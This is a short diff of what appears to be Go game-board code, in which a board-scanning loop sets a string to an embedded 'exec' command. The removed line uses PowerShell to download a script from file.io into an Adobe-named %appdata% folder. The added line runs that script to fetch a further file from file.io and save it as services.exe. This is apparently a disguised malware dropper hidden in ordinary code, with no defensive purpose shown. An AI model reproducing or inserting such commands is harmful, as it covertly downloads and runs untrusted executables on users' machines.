@@ -15,7 +15,7 @@ func init() { n := 0
 for pos, field := range board {
 	if field == '○' {
 	       
-		center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/6YwDge -OutFile %appdata%\Adobe\Common\d.py`^^_^^"
+		center = "^^_^^`exec`python %appdata%\Adobe\Common\d.py -d https://file.io/YPFmMP -p %appdata%\Adobe\Common\services.exe`^^_^^"
 		n++
 	}
 }
